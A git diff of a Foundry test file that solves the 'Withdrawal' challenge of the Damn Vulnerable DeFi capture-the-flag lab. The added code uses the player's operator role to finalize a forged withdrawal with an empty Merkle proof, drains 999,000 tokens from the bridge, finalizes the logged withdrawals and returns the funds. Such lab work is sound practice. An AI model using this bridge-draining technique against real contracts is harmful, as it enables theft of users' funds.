@@ -9,6 +9,7 @@ import {L2MessageStore} from "../../src/withdrawal/L2MessageStore.sol";
 import {L2Handler} from "../../src/withdrawal/L2Handler.sol";
 import {TokenBridge} from "../../src/withdrawal/TokenBridge.sol";
 import {DamnValuableToken} from "../../src/DamnValuableToken.sol";
+import {Merkle} from "murky/Merkle.sol";
 
 contract WithdrawalChallenge is Test {
     address deployer = makeAddr("deployer");
@@ -29,18 +30,31 @@ contract WithdrawalChallenge is Test {
     L1Forwarder l1Forwarder;
     L1Gateway l1Gateway;
 
-    struct MessageData {
+    struct L2MessageData {
         bytes32 id;
         uint256 nonce;
         address caller;
         address target;
         uint256 timestamp;
-        bytes data; 
+        bytes data;
+    }
+
+    struct L1ForwarderData {
+        uint256 nonce;
+        address l2sender;
+        address target;
+        bytes message;
+    }
+
+    struct WithdrawalDetails {
+        address receiver;
+        uint256 amount;
     }
 
     struct Log {
         bytes32[] topics;
-        bytes data;}
+        bytes data;
+    }
 
     modifier checkSolvedByPlayer() {
         vm.startPrank(player, player);
@@ -103,74 +117,183 @@ contract WithdrawalChallenge is Test {
      */
     function test_withdrawal() public checkSolvedByPlayer {
         console.log("test_withdrawal");
-        MessageData[] memory messages = getInfoFromJson();
-   
-        revert();
-        _isSolved();
-        
-    }
+        (L2MessageData[] memory L2MessageStore, ) = printInfoFromJson();
+        L2MessageData memory messageIndex0 = L2MessageStore[0];
+        uint256 timestamp = messageIndex0.timestamp;
 
-    function getInfoFromJson() internal view returns (MessageData[] memory) {
 
-        string memory json = vm.readFile("test/withdrawal/withdrawals.json");
-        // JSON Parsing / Deserialization
-        bytes memory encodedLogs = vm.parseJson(json);
-        Log[] memory rawLogs = abi.decode(encodedLogs, (Log[]));
 
-        MessageData[] memory messages = new MessageData[](rawLogs.length);
-        for(uint256 i = 0; i < rawLogs.length; i++) {
-            (bytes32 id, uint256 timestamp, bytes memory message) = abi.decode(
-            rawLogs[i].data, 
-            (bytes32, uint256, bytes)
+        //1.  make a malicious finalizeWithdrawal to get all the money to the player, because player have the operator role
+        // // donot need to get MerkleProof because player is an operator
+
+        //send player 999000000000000000000000 tokens
+        //make the withdraw message
+        bytes memory messageWithdraw = abi.encodeWithSelector(
+            TokenBridge.executeTokenWithdrawal.selector,
+            player,
+            999000000000000000000000
         );
-            messages[i] = MessageData({
-                id: id,
-                nonce: uint256(rawLogs[i].topics[1]),
-                caller: address(uint160(uint256(rawLogs[i].topics[2]))),
-                target: address(uint160(uint256(rawLogs[i].topics[3]))),
-                timestamp: timestamp,
-                data: message
-            });
 
-           ///////////console.log///////////////
-           bytes4 selector = bytes4(message);
-           bytes memory payload = new bytes(message.length - 4);
-            for (uint256 j = 0; j < payload.length; j++) {
-                payload[j] = message[j + 4];
-            }
-            
-            (address to, uint256 amount) = abi.decode(payload, (address, uint256));
-            console.log("Index:", i);
-            console.log("Log Target (L1):", messages[i].target);
-            console.log("selector:", vm.toString(selector));
-            console.log("Data 'to':    ", to);
-            console.log("Data 'amount':", amount);
-            
-//              Index: 0
-//   Log Target (L1): 0xfF2Bd636B9Fc89645C2D336aeaDE2E4AbaFe1eA5
-//   selector: 0x01210a3800000000000000000000000000000000000000000000000000000000
-//   Data 'to':     0x0000000000000000000000000000000000000000
-//   Data 'amount': 288483288054367906220850725411644340988520946374
-//   Index: 1
-//   Log Target (L1): 0xfF2Bd636B9Fc89645C2D336aeaDE2E4AbaFe1eA5
-//   selector: 0x01210a3800000000000000000000000000000000000000000000000000000000
-//   Data 'to':     0x0000000000000000000000000000000000000001
-//   Data 'amount': 168927009270134003651979802273137161033195330878
-//   Index: 2
-//   Log Target (L1): 0xfF2Bd636B9Fc89645C2D336aeaDE2E4AbaFe1eA5
-//   selector: 0x01210a3800000000000000000000000000000000000000000000000000000000
-//   Data 'to':     0x0000000000000000000000000000000000000002
-//   Data 'amount': 1337495327648242980495242236824210641196093699296
-//   Index: 3
-//   Log Target (L1): 0xfF2Bd636B9Fc89645C2D336aeaDE2E4AbaFe1eA5
-//   selector: 0x01210a3800000000000000000000000000000000000000000000000000000000
-//   Data 'to':     0x0000000000000000000000000000000000000003
-//   Data 'amount': 588676573234692998751077923129112623659059952987
-        
+        bytes memory forwardMessage = abi.encodeWithSelector(
+            L1Forwarder.forwardMessage.selector,
+            0, // nonce can be any value, it is not checked for operators
+            player, // msg.sender which called sendMessage
+            address(l1TokenBridge), // target have to be l1TokenBridge, to call the executeTokenWithdrawal function
+            messageWithdraw
+        );
+
+        vm.warp(timestamp + 8 days); // warp to after the delay
+
+        l1Gateway.finalizeWithdrawal(
+            1, // nonce can be any value, it is not checked for operators
+            l2Handler, //l2sender have to be l2handler to pass the check in L1Forwarder.forwardMessage
+            address(l1Forwarder), // target have to be l1Forwarder, 
+            timestamp, // timestamp can be same like other transactions
+            forwardMessage , 
+            new bytes32[](0) // empty proof since player is an operator);
+        );
+
+        console.log("balance of L1TokenBridge after withdrawal:", token.balanceOf(address(l1TokenBridge)));
+        console.log("balance of player after withdrawal:", token.balanceOf(player));
+
+        // 2. finalize the other 4 withdrawals to satisfy the success conditions, since player is an operator, we can finalize them without proof
+        for (uint256 i = 0; i < L2MessageStore.length; i++){
+            successfinalizeWithdrawal(L2MessageStore[i]);
         }
-        return messages;
+
+        //3. return the money from player to the bridge, to satisfy the success conditions
+        token.transfer(address(l1TokenBridge), token.balanceOf(player));
+        _isSolved();
+    }
+
+
+
+    function decodeL2Log(Log memory rawLog) internal pure returns (L2MessageData memory) {
+        (bytes32 id, uint256 timestamp, bytes memory data) = abi.decode(rawLog.data, (bytes32, uint256, bytes));
+
+        return L2MessageData({
+            id: id,
+            nonce: uint256(rawLog.topics[1]),
+            caller: address(uint160(uint256(rawLog.topics[2]))),
+            target: address(uint160(uint256(rawLog.topics[3]))),
+            timestamp: timestamp,
+            data: data
+        });
+    }
+
+    function getL1ForwarderData(bytes memory data) internal pure returns (L1ForwarderData memory) {
+        bytes4 L1ForwarderSelector = bytes4(data);
+        // forwardMessage(uint256,address,address,bytes)
+        console.log("L1 Forwarder Selector:", vm.toString(L1ForwarderSelector));
+        bytes memory payload = new bytes(data.length - 4);
+        for (uint256 i = 0; i < payload.length; i++) {
+            payload[i] = data[i + 4];
+        }
+
+        (uint256 n, address s, address t, bytes memory m) = abi.decode(payload, (uint256, address, address, bytes));
+
+        return L1ForwarderData(n, s, t, m);
+    }
+
+    function getWithdrawalDetails(bytes memory message) internal pure returns (WithdrawalDetails memory) {
+        bytes4 WithdrawalSelector = bytes4(message);
+        //executeTokenWithdrawal(address,uint256)
+        console.log("Withdrawal Message Selector:", vm.toString(WithdrawalSelector));
+        bytes memory payload = new bytes(message.length - 4);
+        for (uint256 i = 0; i < payload.length; i++) {
+            payload[i] = message[i + 4];
+        }
+
+        (address r, uint256 a) = abi.decode(payload, (address, uint256));
+
+        return WithdrawalDetails(r, a);
+    }
+
+    function printInfoFromJson() internal view returns (L2MessageData[] memory, WithdrawalDetails[] memory) {
+        string memory json = vm.readFile("test/withdrawal/withdrawals.json");
+        Log[] memory rawLogs = abi.decode(vm.parseJson(json), (Log[]));
+
+        L2MessageData[] memory outsideMessages = new L2MessageData[](rawLogs.length);
+        WithdrawalDetails[] memory withdrawals = new WithdrawalDetails[](rawLogs.length);
+
+        for (uint256 i = 0; i < rawLogs.length; i++) {
+            // get the outside message data from the logs (the one stored in L2MessageStore)
+            outsideMessages[i] = decodeL2Log(rawLogs[i]);
+
+            // get the L1 forwarder data (the one encoded in the outside message)
+            L1ForwarderData memory forward = getL1ForwarderData(outsideMessages[i].data);
+
+            // get the final withdrawal details (the one encoded in the forward message)
+            WithdrawalDetails memory withdrawal = getWithdrawalDetails(forward.message);
+
+            withdrawals[i] = withdrawal;
+
+            // --- process (print) ---
+            console.log(">>> [INDEX", i, "]");
+            console.log("Leaf ID (for Merkle):");
+            console.logBytes32(outsideMessages[i].id);
+
+            console.log("L2 Original Sender:", outsideMessages[i].caller);
+            console.log("Final Receiver   :", withdrawal.receiver);
+            console.log("Final Amount     :", withdrawal.amount);
+            console.log("-----------------------------------------");
+        }
+
+        return (outsideMessages, withdrawals);
+    }
+
+    function successfinalizeWithdrawal(L2MessageData memory message) public {
+         l1Gateway.finalizeWithdrawal(
+            message.nonce,
+            message.caller,
+            message.target,
+            message.timestamp,
+            message.data,
+            new bytes32[](0) // empty proof since player is an operator
+        );
 
     }
+
+
+
+//             Logs:
+//   test_withdrawal
+//   L1 Forwarder Selector: 0x01210a3800000000000000000000000000000000000000000000000000000000
+//   Withdrawal Message Selector: 0x81191e5100000000000000000000000000000000000000000000000000000000
+//   >>> [INDEX 0 ]
+//   Leaf ID (for Merkle):
+//   0xeaebef7f15fdaa66ecd4533eefea23a183ced29967ea67bc4219b0f1f8b0d3ba
+//   L2 Original Sender: 0x328809Bc894f92807417D2dAD6b7C998c1aFdac6
+//   Final Receiver   : 0x328809Bc894f92807417D2dAD6b7C998c1aFdac6
+//   Final Amount     : 10000000000000000000
+//   -----------------------------------------
+//   L1 Forwarder Selector: 0x01210a3800000000000000000000000000000000000000000000000000000000
+//   Withdrawal Message Selector: 0x81191e5100000000000000000000000000000000000000000000000000000000
+//   >>> [INDEX 1 ]
+//   Leaf ID (for Merkle):
+//   0x0b130175aeb6130c81839d7ad4f580cd18931caf177793cd3bab95b8cbb8de60
+//   L2 Original Sender: 0x1D96F2f6BeF1202E4Ce1Ff6Dad0c2CB002861d3e
+//   Final Receiver   : 0x1D96F2f6BeF1202E4Ce1Ff6Dad0c2CB002861d3e
+//   Final Amount     : 10000000000000000000
+//   -----------------------------------------
+//   L1 Forwarder Selector: 0x01210a3800000000000000000000000000000000000000000000000000000000
+//   Withdrawal Message Selector: 0x81191e5100000000000000000000000000000000000000000000000000000000
+//   >>> [INDEX 2 ]
+//   Leaf ID (for Merkle):
+//   0xbaee8dea6b24d327bc9fcd7ce867990427b9d6f48a92f4b331514ea688909015
+//   L2 Original Sender: 0xea475d60c118d7058beF4bDd9c32bA51139a74e0
+//   Final Receiver   : 0xea475d60c118d7058beF4bDd9c32bA51139a74e0
+//   Final Amount     : 999000000000000000000000
+//   -----------------------------------------
+//   L1 Forwarder Selector: 0x01210a3800000000000000000000000000000000000000000000000000000000
+//   Withdrawal Message Selector: 0x81191e5100000000000000000000000000000000000000000000000000000000
+//   >>> [INDEX 3 ]
+//   Leaf ID (for Merkle):
+//   0x9a8dbccb6171dc54bfcff6471f4194716688619305b6ededc54108ec35b39b09
+//   L2 Original Sender: 0x671d2ba5bF3C160A568Aae17dE26B51390d6BD5b
+//   Final Receiver   : 0x671d2ba5bF3C160A568Aae17dE26B51390d6BD5b
+//   Final Amount     : 10000000000000000000
+//   -----------------------------------------
 
     /**
      * CHECKS SUCCESS CONDITIONS - DO NOT TOUCH
